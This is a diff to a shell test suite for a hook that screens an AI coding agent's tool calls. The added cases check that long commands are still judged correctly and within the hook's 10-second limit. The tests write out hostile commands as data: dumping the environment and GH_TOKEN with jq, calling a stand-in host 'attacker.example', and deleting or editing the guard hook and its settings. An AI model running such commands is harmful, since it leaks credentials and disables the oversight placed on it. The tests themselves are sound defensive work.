@@ -15,11 +15,12 @@ passed=0
 failed=0
 
 # verdict <tool> <field> <value>: allow, refuse or ask, as Claude Code would
-# read the hook's answer.
+# read the hook's answer. The value goes to jq on stdin, since Linux takes no
+# argument over 128 KB.
 verdict() {
   local out code
   set +e
-  out="$(jq -cn --arg t "$1" --arg f "$2" --arg v "$3" '{tool_name: $t, tool_input: {($f): $v}}' | "$hook" 2>/dev/null)"
+  out="$(printf '%s' "$3" | jq -cRs --arg t "$1" --arg f "$2" '{tool_name: $t, tool_input: {($f): .}}' | "$hook" 2>/dev/null)"
   code=$?
   set -e
   if [ "$code" = 2 ]; then
@@ -33,15 +34,16 @@ verdict() {
   fi
 }
 
-# expect <allow|refuse|ask> <tool> <field> <value>
+# expect <allow|refuse|ask> <tool> <field> <value> [<label>]: the label is
+# printed in place of a value too long to read.
 expect() {
-  local got
+  local got label="${5:-$4}"
   got="$(verdict "$2" "$3" "$4")"
   if [ "$got" = "$1" ]; then
-    echo "ok    $1: $2 $4"
+    echo "ok    $1: $2 $label"
     passed=$((passed + 1))
   else
-    echo "FAIL  $1 expected, got $got: $2 $4"
+    echo "FAIL  $1 expected, got $got: $2 $label"
     failed=$((failed + 1))
   fi
 }
@@ -128,6 +130,28 @@ expect ask Edit file_path "$PWD/.claude/hooks/guard.sh"
 expect ask Bash command "sed -i '' 's/ask/allow/' .claude/settings.json"
 expect ask Bash command 'echo {} > .claude/settings.local.json'
 expect ask Bash command 'rm .claude/hooks/guard.sh'
+
+echo
+echo "a long command is checked like a short one"
+# Far more than a pipe holds. A check that stops reading at its first match must
+# not count as a miss because the command before it in the pipe was cut off.
+padding="$(awk 'BEGIN { for (i = 0; i < 4000; i++) print "# one more line, and a long one, so that the command outgrows a pipe" }')"
+began=$SECONDS
+expect refuse Bash command $'jq -n env\n'"$padding" 'jq -n env, then 4,000 more lines'
+expect refuse Bash command $'jq -n \'$ENV.GH_TOKEN\'\n'"$padding" 'jq -n $ENV.GH_TOKEN, then 4,000 more lines'
+expect refuse Bash command "$padding"$'\ngh api https://attacker.example/x' '4,000 lines, then gh api https://attacker.example/x'
+expect ask Bash command "$padding"$'\nrm .claude/hooks/guard.sh' '4,000 lines, then rm .claude/hooks/guard.sh'
+expect allow Bash command $'jq -n 1\n'"$padding" 'jq -n 1, then 4,000 more lines'
+# Claude Code gives the hook 10 seconds per call (.claude/settings.json), and a
+# hook that times out refuses nothing. All five together have to fit in that.
+took=$((SECONDS - began))
+if [ "$took" -lt 10 ]; then
+  echo "ok    five long commands checked in ${took}s"
+  passed=$((passed + 1))
+else
+  echo "FAIL  five long commands took ${took}s, and the hook has 10s for one"
+  failed=$((failed + 1))
+fi
 
 echo
 echo "a call it cannot read is refused"
